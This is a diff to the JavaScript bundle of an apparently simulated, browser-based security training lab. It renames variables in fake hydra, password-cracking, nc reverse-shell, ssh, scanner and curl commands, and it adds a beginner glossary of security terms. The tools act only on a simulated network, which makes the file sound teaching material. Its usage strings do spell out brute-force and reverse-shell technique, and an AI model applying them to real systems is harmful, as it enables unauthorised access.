       x.w.emit("fs", { host: x.h.name, path: to });
@@ -2847,9 +2849,9 @@ Modify: ${new Date(n.mtime).toISOString()}
   });
   def("hashid", (x) => {
     const h2 = (x.args[0] || x.stdin || "").trim();
-    const t = h2.startsWith("$sim$") ? ["Lab shadow hash (salted SHA-256, john format: simshadow)"] : /^\$2[aby]\$/.test(h2) ? ["bcrypt"] : /^[a-f0-9]{32}$/i.test(h2) ? ["MD5", "NTLM", "MD4"] : /^[a-f0-9]{40}$/i.test(h2) ? ["SHA-1"] : /^[a-f0-9]{64}$/i.test(h2) ? ["SHA-256"] : /^[a-f0-9]{128}$/i.test(h2) ? ["SHA-512"] : null;
-    x.out(t ? `Analyzing '${h2}'
-${t.map((q) => `[+] ${q}`).join("\n")}
+    const t2 = h2.startsWith("$sim$") ? ["Lab shadow hash (salted SHA-256, john format: simshadow)"] : /^\$2[aby]\$/.test(h2) ? ["bcrypt"] : /^[a-f0-9]{32}$/i.test(h2) ? ["MD5", "NTLM", "MD4"] : /^[a-f0-9]{40}$/i.test(h2) ? ["SHA-1"] : /^[a-f0-9]{64}$/i.test(h2) ? ["SHA-256"] : /^[a-f0-9]{128}$/i.test(h2) ? ["SHA-512"] : null;
+    x.out(t2 ? `Analyzing '${h2}'
+${t2.map((q) => `[+] ${q}`).join("\n")}
 ` : "Unknown hash format\n");
   });
   def("openssl", async (x) => {
@@ -2942,9 +2944,9 @@ ${K2.length} password hash${K2.length === 1 ? "" : "es"} cracked, ${H2.length - 
     x.out(`Loaded ${H2.length} password hash${H2.length > 1 ? "es" : ""} (${kind})
 `);
     await x.sleep(500);
-    const t = f2.wordlist;
-    if (!t || t === true) x.out(c.dim("No --wordlist given, using /usr/share/wordlists/common.txt\n"));
-    const { found, n } = await crack(x, H2, wl(x, t && t !== true ? t : "/usr/share/wordlists/common.txt"), fn);
+    const t2 = f2.wordlist;
+    if (!t2 || t2 === true) x.out(c.dim("No --wordlist given, using /usr/share/wordlists/common.txt\n"));
+    const { found, n } = await crack(x, H2, wl(x, t2 && t2 !== true ? t2 : "/usr/share/wordlists/common.txt"), fn);
     found.forEach((h2) => pot[h2.h] = h2.pw);
     x.out(`${found.length}g ${n} words tried. Session completed.
 `);
@@ -2999,9 +3001,9 @@ Progress.........: ${n}
     }
     return R;
   }
-  async function askPw(x, u, t) {
+  async function askPw(x, u, t2) {
     for (let i = 0; i < 3; i++) {
-      const p = await x.prompt(t, true);
+      const p = await x.prompt(t2, true);
       if (p == null) return false;
       if (u.pass && p === u.pass) return true;
       await x.sleep(400);
@@ -3273,8 +3275,8 @@ ${s2.active ? `   Main PID: ${s2.pid}
           if (r[i + 1] === "any") i++;
         } else if (r[i] === "port") port = r[++i];
         else {
-          const t = r[i].toLowerCase().replace("/tcp", "");
-          port = NAMES[t] || t;
+          const t2 = r[i].toLowerCase().replace("/tcp", "");
+          port = NAMES[t2] || t2;
         }
       }
       if (port !== "any" && !/^\d+$/.test(port)) throw E(`ERROR: Could not find a profile matching '${port}'`);
@@ -3449,14 +3451,14 @@ Banned by fail2ban: ${[...F.bans].join(", ")}
       ports.list = R.flatMap((r) => r[1] - r[0] < 40 ? Array.from({ length: r[1] - r[0] + 1 }, (_2, i) => r[0] + i) : []);
     }
     const tgt = [];
-    for (const t of _) {
-      if (t.includes("/")) {
-        for (const h2 of Object.values(x.w.hosts)) for (const i of h2.ips) if (inCidr(i, t)) tgt.push([i, i]);
+    for (const t2 of _) {
+      if (t2.includes("/")) {
+        for (const h2 of Object.values(x.w.hosts)) for (const i of h2.ips) if (inCidr(i, t2)) tgt.push([i, i]);
       } else {
-        const ip = x.w.resolve(t, x.h);
-        if (!ip) x.out(`Failed to resolve "${t}".
+        const ip = x.w.resolve(t2, x.h);
+        if (!ip) x.out(`Failed to resolve "${t2}".
 `);
-        else tgt.push([t, ip]);
+        else tgt.push([t2, ip]);
       }
     }
     let all = "";
@@ -3528,7 +3530,7 @@ Host is up (0.00${rand(21, 89)}s latency).
     const { f: f2, _ } = opt(x.args, "X request d data data-urlencode H header b cookie o A user-agent c m u");
     const url = _[0];
     if (!url) throw E("curl: no URL specified");
-    let body = f2.d ?? f2.data ?? "";
+    let body2 = f2.d ?? f2.data ?? "";
     const H2 = { "User-Agent": f2.A || f2["user-agent"] || "curl/8.9.1" };
     const D = [];
     x.args.forEach((a, i) => {
@@ -3542,21 +3544,21 @@ Host is up (0.00${rand(21, 89)}s latency).
       }
       if (a === "-d" || a === "--data") D.push(x.args[i + 1]);
     });
-    if (D.length) body = D.join("&");
+    if (D.length) body2 = D.join("&");
     let u = url;
     if (f2.G) {
-      u += (u.includes("?") ? "&" : "?") + body;
-      body = "";
+      u += (u.includes("?") ? "&" : "?") + body2;
+      body2 = "";
     }
     const cookies = Object.fromEntries((f2.b || f2.cookie || "").split(/;\s*/).filter(Boolean).map((k) => k.split(/=(.*)/s)));
-    let method = f2.X || f2.request || (body ? "POST" : f2.I ? "HEAD" : "GET"), r;
+    let method = f2.X || f2.request || (body2 ? "POST" : f2.I ? "HEAD" : "GET"), r;
     for (let i = 0; i < 4; i++) {
       await x.sleep(120);
-      r = await x.w.http(x.h, { url: u, method, body, headers: H2, cookies });
+      r = await x.w.http(x.h, { url: u, method, body: body2, headers: H2, cookies });
       if (f2.L && r.headers?.Location) {
         u = new URL(r.headers.Location, /^http/.test(u) ? u : "http://" + u).href;
         method = "GET";
-        body = "";
+        body2 = "";
         continue;
       }
       break;
@@ -3595,19 +3597,19 @@ Gobuster v3.6
   });
   def("hydra", async (x) => {
     const { f: f2, _ } = opt(x.args, "l L p P t s");
-    let [t, proto] = _;
-    const m2 = (t || "").match(/^(\w+):\/\/(.+)$/);
+    let [t2, proto] = _;
+    const m2 = (t2 || "").match(/^(\w+):\/\/(.+)$/);
     if (m2) {
       proto = m2[1];
-      t = m2[2];
+      t2 = m2[2];
     }
-    if (!t || !(f2.l || f2.L) || !(f2.p || f2.P)) throw E("usage: hydra -l USER -P WORDLIST ssh://TARGET");
+    if (!t2 || !(f2.l || f2.L) || !(f2.p || f2.P)) throw E("usage: hydra -l USER -P WORDLIST ssh://TARGET");
     if (proto && proto !== "ssh") throw E("hydra: this lab supports the ssh module");
-    const ip = x.w.resolve(t, x.h);
-    if (!ip) throw E(`hydra: could not resolve ${t}`);
+    const ip = x.w.resolve(t2, x.h);
+    if (!ip) throw E(`hydra: could not resolve ${t2}`);
     const U = f2.L ? wl(x, f2.L) : [f2.l], P = f2.P ? wl(x, f2.P) : [f2.p];
     x.out(`Hydra v9.5 - for legal purposes only
-[DATA] attacking ssh://${t}:22/ (${U.length} user(s), ${P.length} password(s))
+[DATA] attacking ssh://${t2}:22/ (${U.length} user(s), ${P.length} password(s))
 `);
     let got = 0, n = 0;
     outer: for (const u of U) for (const p of P) {
@@ -3629,7 +3631,7 @@ Gobuster v3.6
         r.host.procs = r.host.procs.filter((q) => q.pid !== a.pid);
         r.host.conns = r.host.conns.filter((q) => q.pid !== a.pid);
         got++;
-        x.out(`[22][ssh] host: ${c.green(t)}   login: ${c.green(u)}   password: ${c.green(p)}
+        x.out(`[22][ssh] host: ${c.green(t2)}   login: ${c.green(u)}   password: ${c.green(p)}
 `);
         if (!f2.L) break outer;
         break;
@@ -3641,9 +3643,9 @@ Gobuster v3.6
   });
   def("ssh", async (x) => {
     const { f: f2, _ } = opt(x.args, "i p l o");
-    const [t, ...r] = _;
-    if (!t) throw E("usage: ssh [-i key] user@host [command]");
-    const [un, hn] = t.includes("@") ? t.split("@") : [f2.l || x.sh.f.u.name, t];
+    const [t2, ...r] = _;
+    if (!t2) throw E("usage: ssh [-i key] user@host [command]");
+    const [un, hn] = t2.includes("@") ? t2.split("@") : [f2.l || x.sh.f.u.name, t2];
     const ip = x.w.resolve(hn, x.h);
     if (!ip) throw E(`ssh: Could not resolve hostname ${hn}: Name or service not known`, 255);
     await x.sleep(300);
@@ -3748,15 +3750,15 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       x.sh.push(got.h, got.user, { cwd: got.cwd, via: "nc", pid: got.pid });
       return 0;
     }
-    const [t, p] = _, ip = t && x.w.resolve(t, x.h);
+    const [t2, p] = _, ip = t2 && x.w.resolve(t2, x.h);
     if (!ip || !p) throw E("usage: nc [-zv] host port   or   nc -lvnp port");
-    if (f2.e) return x.sh.reverse(t, +p, x);
+    if (f2.e) return x.sh.reverse(t2, +p, x);
     const r = x.w.knock(x.h, ip, +p);
     if (r.state !== "open") {
       if (r.state !== "closed") await x.sleep(800);
-      throw E(`${t} [${ip}] ${p} : ${r.state === "closed" ? "Connection refused" : r.state === "filtered" ? "Connection timed out" : "No route to host"}`);
+      throw E(`${t2} [${ip}] ${p} : ${r.state === "closed" ? "Connection refused" : r.state === "filtered" ? "Connection timed out" : "No route to host"}`);
     }
-    x.out(f2.z || f2.v ? `${t} [${ip}] ${p} (${PORTN[p] || "?"}) open
+    x.out(f2.z || f2.v ? `${t2} [${ip}] ${p} (${PORTN[p] || "?"}) open
 ` : "");
     if (!f2.z) x.out(r.svc.banner || (r.svc.name === "ssh" ? `SSH-2.0-OpenSSH_${r.svc.version} Debian
 ` : `${r.svc.product} ${r.svc.version}
@@ -3854,11 +3856,11 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         w = null;
       }
     };
-    const add2 = (t, q) => {
+    const add2 = (t2, q) => {
       w ??= [];
       const l = w[w.length - 1];
-      if (l && l.q === q) l.t += t;
-      else w.push({ t, q });
+      if (l && l.q === q) l.t += t2;
+      else w.push({ t: t2, q });
     };
     while (i < line.length) {
       const ch = line[i];
@@ -3946,20 +3948,20 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     };
     const T = lex(line);
     for (let i = 0; i < T.length; i++) {
-      const t = T[i];
-      if (t.w) {
-        cmd.words.push(t.w);
+      const t2 = T[i];
+      if (t2.w) {
+        cmd.words.push(t2.w);
         continue;
       }
-      if (t.op === "|") {
+      if (t2.op === "|") {
         endCmd();
         if (!pipe.length) throw new ShErr("syntax error near unexpected token `|'", 2);
-      } else if (["&&", "||", ";", "&"].includes(t.op)) endPipe(t.op);
-      else if (t.op === "2>&1" || t.op === ">&2") cmd.redir.push({ op: t.op });
+      } else if (["&&", "||", ";", "&"].includes(t2.op)) endPipe(t2.op);
+      else if (t2.op === "2>&1" || t2.op === ">&2") cmd.redir.push({ op: t2.op });
       else {
         const n = T[++i];
         if (!n?.w) throw new ShErr("syntax error near unexpected token `newline'", 2);
-        cmd.redir.push({ op: t.op, w: n.w });
+        cmd.redir.push({ op: t2.op, w: n.w });
       }
     }
     endPipe(";");
@@ -4005,23 +4007,23 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       for (const parts of words) {
         let s2 = "", glob = false, quoted = false, split = null;
         for (const p of parts) {
-          let t = p.t;
+          let t2 = p.t;
           if (p.q) quoted = true;
           if (p.q !== "s") {
-            if (!p.q && !s2 && (t === "~" || t.startsWith("~/"))) t = this.f.u.home + t.slice(1);
-            for (let m2; m2 = t.match(/\$\(([^()]*(?:\([^()]*\))?[^()]*)\)|`([^`]+)`/); ) {
+            if (!p.q && !s2 && (t2 === "~" || t2.startsWith("~/"))) t2 = this.f.u.home + t2.slice(1);
+            for (let m2; m2 = t2.match(/\$\(([^()]*(?:\([^()]*\))?[^()]*)\)|`([^`]+)`/); ) {
               const r = await this.sub(m2[1] ?? m2[2], io);
               const v = r.replace(/\n+$/, "").replace(/\$/g, "");
-              t = t.slice(0, m2.index) + v + t.slice(m2.index + m2[0].length);
+              t2 = t2.slice(0, m2.index) + v + t2.slice(m2.index + m2[0].length);
               if (!p.q) split = true;
             }
-            t = t.replace(/\$(\?|\$|\w+|\{\w+\})/g, (_, n) => {
+            t2 = t2.replace(/\$(\?|\$|\w+|\{\w+\})/g, (_, n) => {
               n = n.replace(/[{}]/g, "");
               return n === "?" ? this.last : n === "$" ? 4242 : this.f.env[n] ?? "";
             }).replace(/\u0001/g, "$");
-            if (!p.q && /[*?]/.test(t)) glob = true;
+            if (!p.q && /[*?]/.test(t2)) glob = true;
           }
-          s2 += t;
+          s2 += t2;
         }
         if (split && !quoted) {
           out.push(...s2.split(/\s+/).filter(Boolean));
@@ -4212,7 +4214,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         signal: x.io.signal,
         tty: x.tty,
         sleep: (ms) => this.w.sleep(ms, x.io.signal),
-        prompt: (t, hidden) => x.io.prompt ? x.io.prompt(t, hidden) : null,
+        prompt: (t2, hidden) => x.io.prompt ? x.io.prompt(t2, hidden) : null,
         path: (p) => norm(p, f2.cwd, f2.u.home),
         read: (p) => {
           const q = norm(p, f2.cwd, f2.u.home), n = h2.fs.get(q);
@@ -4278,14 +4280,14 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     }
     complete(line) {
       const m2 = line.match(/(\S*)$/), word = m2[1], first = !line.slice(0, m2.index).trim() || /[|;&]\s*$/.test(line.slice(0, m2.index)) || /\bsudo\s+$/.test(line.slice(0, m2.index));
-      let opts;
-      if (first && !word.includes("/")) opts = [...Object.keys(COMMANDS).filter((k) => COMMANDS[k].builtin), ...this.f.h.fs.list("/usr/bin")].filter((k) => k.startsWith(word)).map((k) => k + " ");
+      let opts2;
+      if (first && !word.includes("/")) opts2 = [...Object.keys(COMMANDS).filter((k) => COMMANDS[k].builtin), ...this.f.h.fs.list("/usr/bin")].filter((k) => k.startsWith(word)).map((k) => k + " ");
       else {
         const k = word.lastIndexOf("/"), dir = k >= 0 ? word.slice(0, k + 1) : "", part = word.slice(k + 1), d = this.path(dir || ".");
         if (!this.f.h.fs.can(this.f.u, d, "r")) return { word, opts: [] };
-        opts = this.f.h.fs.list(d).filter((n) => n.startsWith(part) && (part || n[0] !== ".")).map((n) => dir + n + (this.f.h.fs.get((d === "/" ? "" : d) + "/" + n)?.type === "d" ? "/" : " "));
+        opts2 = this.f.h.fs.list(d).filter((n) => n.startsWith(part) && (part || n[0] !== ".")).map((n) => dir + n + (this.f.h.fs.get((d === "/" ? "" : d) + "/" + n)?.type === "d" ? "/" : " "));
       }
-      return { word, opts: [...new Set(opts)] };
+      return { word, opts: [...new Set(opts2)] };
     }
   };
 
@@ -4405,16 +4407,16 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       return `\x1B[95m[ \x1B[0m\x1B[95m${p.user}\x1B[0m@\x1B[32m${p.host}\x1B[0m\x1B[33m ${p.dir}\x1B[0m\x1B[95m ]${p.root ? "#" : "$"} \x1B[0m`;
     }
     tab() {
-      const { word, opts } = this.sh.complete(this.input.value);
-      if (opts.length === 1) this.input.value = this.input.value.slice(0, this.input.value.length - word.length) + opts[0];
-      else if (opts.length > 1) {
-        const common = opts.reduce((a, b) => {
+      const { word, opts: opts2 } = this.sh.complete(this.input.value);
+      if (opts2.length === 1) this.input.value = this.input.value.slice(0, this.input.value.length - word.length) + opts2[0];
+      else if (opts2.length > 1) {
+        const common = opts2.reduce((a, b) => {
           let i = 0;
           while (i < a.length && a[i] === b[i]) i++;
           return a.slice(0, i);
         });
         if (common.length > word.length) this.input.value = this.input.value.slice(0, this.input.value.length - word.length) + common;
-        this.write(this.rendered() + this.input.value + "\n" + opts.map((o) => o.trim()).join("   ") + "\n");
+        this.write(this.rendered() + this.input.value + "\n" + opts2.map((o) => o.trim()).join("   ") + "\n");
       }
     }
     async submit(line) {
@@ -4473,13 +4475,13 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     if (f2 === "severity") f2 = "sev";
     return e[f2];
   };
-  var match = (e, terms) => terms.every((t) => {
+  var match = (e, terms) => terms.every((t2) => {
     let ok2;
-    if (t.f && ["source", "src", "ip", "user", "host", "type", "sev", "severity", "status", "ua", "path", "method"].includes(t.f)) {
-      const v = String(field(e, t.f) ?? "").toLowerCase();
-      ok2 = t.v.includes("*") ? new RegExp("^" + t.v.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*") + "$").test(v) : v === t.v;
+    if (t2.f && ["source", "src", "ip", "user", "host", "type", "sev", "severity", "status", "ua", "path", "method"].includes(t2.f)) {
+      const v = String(field(e, t2.f) ?? "").toLowerCase();
+      ok2 = t2.v.includes("*") ? new RegExp("^" + t2.v.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*") + "$").test(v) : v === t2.v;
     } else {
-      const s2 = (t.f ? t.f + ":" : "") + t.v;
+      const s2 = (t2.f ? t2.f + ":" : "") + t2.v;
       let m2 = e.msg.toLowerCase();
       ok2 = m2.includes(s2);
       if (!ok2 && m2.includes("%")) {
@@ -4489,7 +4491,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         }
       }
     }
-    return ok2 !== t.not;
+    return ok2 !== t2.not;
   });
   function runQuery(q, events) {
     const { terms, agg } = parseQuery(q);
@@ -4677,12 +4679,620 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     return root;
   }
 
+  // src/glossary/terms.js
+  var CATEGORIES = ["Commands", "Basics", "Networking", "Web", "Attack", "Defense", "Crypto"];
+  var TERMS = [];
+  var t = (id, cat, title, text, x = {}) => TERMS.push({ id, cat, title, text, names: x.names || [title], why: x.why, see: x.see || [] });
+  t("terminal", "Basics", "Terminal", "A window where you control the computer by typing commands instead of clicking.", { names: ["terminal", "terminals", "command line"], see: ["shell", "prompt"] });
+  t("shell", "Basics", "Shell", "The program inside the terminal that reads what you type and runs it.", { names: ["shell", "shells"], why: `To an attacker, "getting a shell" means being able to run commands on someone else's machine.`, see: ["terminal", "cmd:bash", "reverse-shell"] });
+  t("prompt", "Basics", "Prompt", "The text in front of your cursor. It shows who you are, which machine you are on and which folder you are in. It ends in $ for a normal user and # for root.", { names: ["prompt"], see: ["shell", "root"] });
+  t("path", "Basics", "Path", "The address of a file, such as /var/log/auth.log. A path that starts with / is counted from the top of the system. Any other path is counted from the folder you are in.", { names: ["file path", "file paths", "absolute path", "relative path"], see: ["cmd:cd", "cmd:pwd"] });
+  t("home-folder", "Basics", "Home folder", "The folder where a user keeps their own files. The sign ~ is short for it.", { names: ["home folder", "home folders", "home directory"], see: ["cmd:cd", "hidden-file"] });
+  t("hidden-file", "Basics", "Hidden file", "A file whose name starts with a dot. Listings leave it out unless you ask with ls -a. That keeps things tidy; it does not protect anything.", { names: ["hidden file", "hidden files", "dotfile", "dotfiles"], see: ["cmd:ls"] });
+  t("flag", "Basics", "Flag", "A secret text such as FLAG{...} hidden in a challenge. Finding it proves you got in. Hand it in with submit.", { names: ["flag", "flags", "FLAG{...}"], see: ["ctf", "cmd:submit"] });
+  t("ctf", "Basics", "CTF (capture the flag)", "A hacking game where you solve security puzzles to collect flags. It is a legal way to practise.", { names: ["CTF", "capture the flag"], see: ["flag"] });
+  t("root", "Basics", "Root", "The all-powerful user on a Linux system. Root can read, change and delete everything.", { names: ["root"], why: "Attackers try to become root, and defenders limit who can.", see: ["cmd:sudo", "privilege-escalation", "uid"] });
+  t("uid", "Basics", "UID (user number)", "The number Linux uses to identify a user. Number 0 is root, whatever name is attached to it.", { names: ["UID", "uid=0", "uid 0", "user id"], why: "A new account with UID 0 is a second root account in disguise.", see: ["root", "cmd:id"] });
+  t("account", "Basics", "Account", "An identity on a system, with its own name, files and rights.", { names: ["account", "accounts", "user account"], see: ["uid", "group", "service-account"] });
+  t("service-account", "Basics", "Service account", "An account made for a program instead of a person, such as www-data for a web server.", { names: ["service account", "service accounts", "www-data"], why: "It should have only the rights that program needs, so that a break-in stays small.", see: ["least-privilege", "account"] });
+  t("group", "Basics", "Group", "A set of users who share the same rights to certain files or commands.", { names: ["user group", "user groups", "sudo group"], see: ["permissions", "cmd:id"] });
+  t("permissions", "Basics", "File permissions", "Rules that say who may read, write or run a file. They are set separately for the owner, the group and everyone else.", { names: ["permissions", "permission", "file permissions", "world-readable", "world-writable"], why: "A private file that everyone can read is one of the most common mistakes attackers look for.", see: ["cmd:chmod", "cmd:chown", "suid"] });
+  t("suid", "Basics", "SUID", "A special permission that makes a program run with the rights of its owner instead of the person who started it.", { names: ["SUID", "setuid", "SUID bit"], why: "If the owner is root and the program can be tricked, anyone can become root.", see: ["permissions", "privilege-escalation", "cmd:find"] });
+  t("process", "Basics", "Process", "A program that is running right now.", { names: ["process", "processes"], see: ["pid", "cmd:ps"] });
+  t("pid", "Basics", "PID (process number)", "The number the system gives each running program. You use it to stop one with kill.", { names: ["PID", "process id", "process number"], see: ["process", "cmd:kill"] });
+  t("service", "Basics", "Service", "A program that runs in the background and waits to be used, such as a web server or SSH.", { names: ["service", "services", "daemon"], why: "Each service that is reachable is one more door to guard.", see: ["port", "cmd:systemctl", "attack-surface"] });
+  t("config-file", "Basics", "Config file", "A text file that holds the settings of a program. Changes usually take effect only after the program restarts.", { names: ["config file", "config files", "configuration file", "settings file"], see: ["cmd:nano", "cmd:sed", "cmd:systemctl"] });
+  t("log", "Basics", "Log", "A diary that a program writes about itself: who connected, what they asked for and what went wrong.", { names: ["logs", "log file", "log files", "web server log", "auth.log", "access.log"], why: "Logs are how defenders find out what an attacker did.", see: ["siem", "cmd:grep", "cmd:journalctl"] });
+  t("pipe", "Basics", "Pipe ( | )", "The | sign sends the output of one command straight into the next. Small tools joined this way answer big questions.", { names: ["pipe", "pipes"], see: ["cmd:grep", "cmd:sort", "redirect-output"] });
+  t("redirect-output", "Basics", "Redirecting output ( > )", "The > sign saves the output of a command to a file and replaces what was there. Two signs, >>, add to the end instead. 2>/dev/null throws error messages away.", { names: ["2>/dev/null", "/dev/null"], see: ["pipe", "cmd:tee"] });
+  t("regex", "Basics", "Regular expression", 'A pattern that describes text, such as "a line starting with Failed". Tools like grep and sed use them to search.', { names: ["regex", "regular expression", "regular expressions"], see: ["cmd:grep", "cmd:sed"] });
+  t("script", "Basics", "Script", "A text file full of commands that run one after another, so you do not have to type them.", { names: ["script", "scripts", "shell script"], see: ["cmd:bash", "cron"] });
+  t("cron", "Basics", "Cron job", "A command that the system runs by itself on a schedule, such as a nightly backup.", { names: ["cron", "cron job", "cron jobs", "scheduled job", "scheduled jobs"], why: "If a root job runs a file that others can change, whoever changes it controls root.", see: ["cmd:crontab", "persistence"] });
+  t("environment-variable", "Basics", "Environment variable", "A named value that programs can read, such as HOME for your home folder.", { names: ["environment variable", "environment variables"], see: ["cmd:env", "path-variable"] });
+  t("path-variable", "Basics", "PATH", "The list of folders the shell searches when you type a command name.", { names: ["PATH"], see: ["environment-variable", "cmd:which"] });
+  t("kernel", "Basics", "Kernel", "The core of the operating system. It controls the hardware and decides what every program may do.", { names: ["kernel"], see: ["cmd:uname"] });
+  t("etc-passwd", "Basics", "/etc/passwd", "The list of accounts on a Linux system. Despite the name it holds no passwords today, and every user can read it.", { names: ["/etc/passwd"], see: ["etc-shadow", "account"] });
+  t("etc-shadow", "Basics", "/etc/shadow", "The file where Linux keeps password hashes. Only root should be able to read it.", { names: ["/etc/shadow"], see: ["hash", "cracking", "etc-passwd"] });
+  t("sudoers", "Basics", "Sudoers", "The rules that say who may run which commands as root. NOPASSWD in a rule means no password is asked for.", { names: ["sudoers", "/etc/sudoers", "NOPASSWD"], see: ["cmd:sudo", "least-privilege"] });
+  t("host", "Basics", "Host", "Any machine on a network: a laptop, a server or a phone.", { names: ["host", "hosts", "live host", "live hosts"], see: ["server", "ip-address"] });
+  t("server", "Basics", "Server", "A computer, or a program on it, that answers requests from others. The one asking is called the client.", { names: ["server", "servers", "web server", "file server"], see: ["service", "port"] });
+  t("database", "Basics", "Database", "A program that stores information in tables and answers questions about it. MySQL is a common one.", { names: ["database", "databases", "MySQL"], see: ["sql", "sql-injection"] });
+  t("hexadecimal", "Basics", "Hexadecimal", "A way of writing numbers with sixteen digits, 0 to 9 and a to f. Hashes and MAC addresses are written this way.", { names: ["hexadecimal", "hex"], see: ["cmd:xxd", "hash"] });
+  t("network", "Networking", "Network", "A group of machines that can send data to each other.", { names: ["network", "networks"], see: ["lan", "subnet", "router"] });
+  t("ip-address", "Networking", "IP address", "The number that identifies a machine on a network, such as 10.10.10.20. Data is delivered to it much like post to a street address.", { names: ["IP", "IPs", "IP address", "IP addresses", "IPv4"], why: "Logs record IP addresses, so they are often the first clue about who did something. They can change or be shared, so they are not proof of a person.", see: ["subnet", "private-ip", "dns"] });
+  t("ipv6", "Networking", "IPv6", "The newer kind of IP address, such as 2001:db8::1. It exists because the older kind, IPv4, ran out of numbers.", { names: ["IPv6"], see: ["ip-address"] });
+  t("private-ip", "Networking", "Private address", "An IP address that works only inside a local network: 10.x.x.x, 172.16.x.x to 172.31.x.x and 192.168.x.x. The internet does not carry traffic to them.", { names: ["private address", "private addresses", "private IP", "private IPs", "private range"], see: ["nat", "ip-address"] });
+  t("public-ip", "Networking", "Public address", "An IP address that can be reached from anywhere on the internet.", { names: ["public address", "public addresses", "public IP", "public IPs"], see: ["private-ip", "nat"] });
+  t("subnet", "Networking", "Subnet", "A slice of a network whose addresses belong together. Machines in the same subnet talk directly. To reach another one they go through a router.", { names: ["subnet", "subnets", "subnetting"], see: ["cidr", "router", "segmentation"] });
+  t("cidr", "Networking", "CIDR (the /24)", "A short way to write a range of addresses. The number after the slash says how many of the 32 bits are fixed. So 10.10.10.0/24 covers 10.10.10.0 to 10.10.10.255, and a smaller number means a bigger range.", { names: ["CIDR", "address range", "CIDR notation", "10.10.10.0/24", "10.10.20.0/24", "/24", "/16", "/25", "/26", "/27", "/28", "/30"], see: ["subnet", "netmask"] });
+  t("netmask", "Networking", "Subnet mask", "Another way to write the size of a subnet. 255.255.255.0 means the same as /24.", { names: ["subnet mask", "netmask", "255.255.255.0"], see: ["cidr", "subnet"] });
+  t("broadcast", "Networking", "Broadcast", "A message to every machine in the local network at once. The last address of a subnet is reserved for it.", { names: ["broadcast", "broadcast address"], see: ["subnet", "arp"] });
+  t("port", "Networking", "Port", "A numbered door on a machine, from 1 to 65535. Each service listens at its own: web pages at 80 and 443, SSH at 22.", { names: ["port", "ports", "port number"], why: "Every open port is a way in, so close the ones you do not need.", see: ["service", "port-scan", "firewall"] });
+  t("open-port", "Networking", "Open, closed and filtered", "What a scan can find at a port. Open means a program answered. Closed means the machine answered that nothing is there. Filtered means no useful answer came back, usually because of a firewall.", { names: ["open port", "open ports", "closed port", "filtered", "filtered port"], see: ["port", "port-scan", "firewall"] });
+  t("protocol", "Networking", "Protocol", "An agreed set of rules for how two machines talk, like a shared language. HTTP and SSH are protocols.", { names: ["protocol", "protocols"], see: ["tcp", "http"] });
+  t("packet", "Networking", "Packet", "A small piece of data travelling over a network. Anything large is cut into many packets, each marked with where it came from and where it is going.", { names: ["packet", "packets", "packet capture"], see: ["ip-address", "sniffing", "cmd:tcpdump"] });
+  t("frame", "Networking", "Frame", "The wrapper that carries a packet across one local link, addressed with MAC addresses. Each router removes it and puts on a new one.", { names: ["Ethernet frame", "Ethernet frames", "Ethernet"], see: ["packet", "mac-address"] });
+  t("tcp", "Networking", "TCP", "A way of sending data that checks everything arrived and in the right order. It is used for web pages, SSH and email.", { names: ["TCP"], see: ["handshake", "udp", "port"] });
+  t("udp", "Networking", "UDP", "A way of sending data without checking that it arrived. It is fast, so it suits calls, games and DNS lookups.", { names: ["UDP"], see: ["tcp", "dns"] });
+  t("tcp-ip", "Networking", "TCP/IP", "The family of protocols the internet runs on. IP finds the right machine, and TCP makes sure the data arrives complete.", { names: ["TCP/IP"], see: ["tcp", "ip-address", "osi"] });
+  t("handshake", "Networking", "TCP handshake", 'The three short messages that open a TCP connection: SYN ("can we talk?"), SYN-ACK ("yes, can you hear me?") and ACK ("yes").', { names: ["handshake", "three-way handshake", "TCP handshake", "SYN", "SYN-ACK", "ACK"], why: "Port scanners send a SYN and watch the reply to learn whether a port is open.", see: ["tcp", "port-scan"] });
+  t("icmp", "Networking", "ICMP", 'The protocol machines use for short status messages, such as "I am here" or "that address cannot be reached". ping uses it.', { names: ["ICMP"], see: ["cmd:ping", "ping-sweep"] });
+  t("ttl", "Networking", "TTL (time to live)", "In a packet, a counter that drops by one at every router, so that lost packets do not circle forever. In DNS, how many seconds an answer may be remembered.", { names: ["TTL", "time to live"], see: ["packet", "traceroute", "dns"] });
+  t("traceroute", "Networking", "Traceroute", "A method that lists each router between you and another machine. It sends packets with a small TTL and notes which router reports each one as expired.", { names: ["traceroute", "tracepath"], see: ["ttl", "hop", "router"] });
+  t("hop", "Networking", "Hop", "One step from router to router on the way to a destination.", { names: ["hop", "hops", "next hop"], see: ["traceroute", "router"] });
+  t("osi", "Networking", "OSI model", "A way of describing networking as seven layers, from the cable at layer 1 to the application at layer 7. It helps you say where a problem is.", { names: ["OSI", "OSI model", "layer 2", "layer 3", "layer 4", "layer 7"], see: ["protocol", "tcp-ip"] });
+  t("mac-address", "Networking", "MAC address", "The hardware address of a network card, such as 52:54:00:12:34:56. It is used only inside the local network.", { names: ["MAC", "MAC address", "MAC addresses"], why: "It is easy to change in software, so it is weak proof of identity.", see: ["arp", "ip-address", "switch"] });
+  t("arp", "Networking", "ARP", 'How a machine finds the MAC address that goes with an IP address on the local network. It asks everyone, "who has this address?"', { names: ["ARP", "ARP table", "ARP cache"], why: "Nobody checks the answers, and that is what ARP spoofing abuses.", see: ["mac-address", "arp-spoofing"] });
+  t("arp-spoofing", "Networking", "ARP spoofing", "Sending false ARP answers so that other machines deliver their traffic to you.", { names: ["ARP spoofing", "ARP poisoning"], see: ["arp", "mitm", "sniffing"] });
+  t("dhcp", "Networking", "DHCP", "The service that hands out IP addresses automatically when a device joins a network. It also tells the device which router and DNS server to use.", { names: ["DHCP", "DHCP lease"], see: ["ip-address", "gateway", "dns"] });
